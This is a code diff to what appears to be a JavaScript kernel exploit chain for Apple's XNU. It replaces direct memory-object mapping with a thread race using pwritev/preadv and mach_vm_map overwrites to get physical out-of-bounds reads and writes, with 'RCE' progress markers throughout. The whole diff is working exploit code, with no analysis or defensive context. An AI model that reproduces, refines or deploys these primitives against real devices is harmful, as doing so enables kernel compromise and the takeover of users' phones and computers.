@@ -988,46 +988,43 @@
     let read_race_succeeded = false;
     let kr = 0n;
     for (let try_idx = 0n; try_idx < highiest_success_idx + 100n; try_idx++) {
-      uwrite64(_marker_surface + 0x3F18n, 0x5243453100000000n + try_idx); // "RCE1"+try_idx
+      uwrite64(_marker_surface + 0x3F18n, 0x5243453100000000n + try_idx);
       uwrite64(_marker_surface + 0x3F20n, try_idx);
-      // Direct: map MO page at pc_address (replaces tcall + VFS race)
-      kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), PAGE_SIZE, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, mo, mo_offset, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-      if (kr != KERN_SUCCESS) {
-        LOG("[-] mach_vm_map MO failed: " + kr.hex());
-        break;
-      }
-      // Read directly from mapped MO page
-      let total = size;
-      if (offset + size > PAGE_SIZE) total = PAGE_SIZE - offset;
-      for (let i = 0n; i < total; i += 8n) {
-        uwrite64(buffer + i, uread64(pc_address + offset + i));
-      }
-      uwrite64(_marker_surface + 0x3F18n, 0x5243453300000000n + try_idx); // "RCE3"+try_idx
-      let marker = uread64(buffer);
-      if (marker != random_marker) {
-        read_race_succeeded = true;
-        success_read_count += 0x1n;
-        if (try_idx > highiest_success_idx) {
-          highiest_success_idx = try_idx;
-        }
-        break;
-      }
-      if (try_idx == 5000n) {
-        break;
-      }
-    }
-    // Restore original pc_object mapping if we overwrote it
-    if (read_race_succeeded) {
+      // Set up iov: read from pc_address + offset, write to file
+      uwrite64(iov + 0x00n, pc_address + 0x3f00n);
+      uwrite64(iov + 0x08n, offset + size);
+      uwrite64(pc_address + 0x3f00n + offset, random_marker);
+      // Spawn tcall thread: nanosleep → mach_vm_map(FIXED|OVERWRITE, pc_address, MO)
+      let race_thread = spawn_overwrite_thread(mo, mo_offset);
+      if (race_thread == 0n) continue;
+      // Main thread: pwritev from pc_address to file (race with thread)
+      let w = pwritev(read_fd, iov, 1n, 0x3f00n);
+      fcall(PTHREAD_DETACH, race_thread);
+      usleep(10000n);
+      fcall(MUNMAP, _cleanup_stack2_base, _cleanup_stack2_size);
+      fcall(FREE, _cleanup_attr);
+      uwrite64(_marker_surface + 0x3F18n, 0x5243453300000000n + try_idx);
+      // Restore pc_address
       kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-      if (kr != KERN_SUCCESS) {
-        LOG("[-] mach_vm_map restore failed!!!");
-        exit(0n);
+      if (kr != KERN_SUCCESS) { LOG("[-] restore failed!!!"); exit(0n); }
+      uwrite64(_marker_surface + 0x3F18n, 0x5243453500000000n + try_idx);
+      // Read MO data from file via pread
+      if (w == 0xFFFFFFFFFFFFFFFFn) {
+        let r = pread(read_fd, buffer, size, 0x3f00n + offset);
+        let marker = uread64(buffer);
+        if (marker != random_marker) {
+          read_race_succeeded = true;
+          success_read_count += 0x1n;
+          if (try_idx > highiest_success_idx) highiest_success_idx = try_idx;
+          break;
+        } else {
+          usleep(1n);
+        }
       }
+      if (try_idx == 5000n) break;
     }
-    if (read_race_succeeded == false) {
-      return 1n;
-    }
-    return KERN_SUCCESS;
+    uwrite64(target_object_sync_ptr, 0n);
+    return read_race_succeeded ? KERN_SUCCESS : 1n;
   }
   function physical_oob_read_mo_with_retry(memory_object, seeking_offset, oob_size, oob_offset, read_buffer) {
     while (true) {
@@ -1038,26 +1035,26 @@
     }
   }
   function physical_oob_write_mo(mo, mo_offset, size, offset, buffer) {
-    let kr = 0n;
-    // Direct: map MO page at pc_address, write data, restore
-    kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), PAGE_SIZE, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, mo, mo_offset, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-    if (kr != KERN_SUCCESS) {
-      LOG("[-] mach_vm_map MO write failed: " + kr.hex());
-      return;
+    // Write buffer data to file first
+    pwrite(write_fd, buffer, size, 0x3f00n + offset);
+    // VFS write race: spawn thread to map MO, then preadv from file to pc_address
+    for (let try_idx = 0n; try_idx < 20n; try_idx++) {
+      let race_thread = spawn_overwrite_thread(mo, mo_offset);
+      if (race_thread == 0n) continue;
+      uwrite64(iov + 0x00n, pc_address + 0x3f00n);
+      uwrite64(iov + 0x08n, offset + size);
+      preadv(write_fd, iov, 1n, 0x3f00n);
+      fcall(PTHREAD_DETACH, race_thread);
+      usleep(10000n);
+      fcall(MUNMAP, _cleanup_stack2_base, _cleanup_stack2_size);
+      fcall(FREE, _cleanup_attr);
+      kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+      if (kr != KERN_SUCCESS) {
+        LOG("[-] physical_oob_write_mo restore failed!!!");
+        exit(0n);
+      }
     }
-    // Write directly to mapped MO page
-    let total = size;
-    if (offset + size > PAGE_SIZE) total = PAGE_SIZE - offset;
-    for (let i = 0n; i < total; i += 8n) {
-      uwrite64(pc_address + offset + i, uread64(buffer + i));
-    }
-    uwrite64(_marker_surface + 0x3F18n, 0x5243453900000000n); // "RCE9" — write done
-    // Restore original pc_object mapping
-    kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-    if (kr != KERN_SUCCESS) {
-      LOG("[-] mach_vm_map restore failed!!!");
-      exit(0n);
-    }
+    uwrite64(target_object_sync_ptr, 0n);
     return;
   }
   let control_socket = 0n;
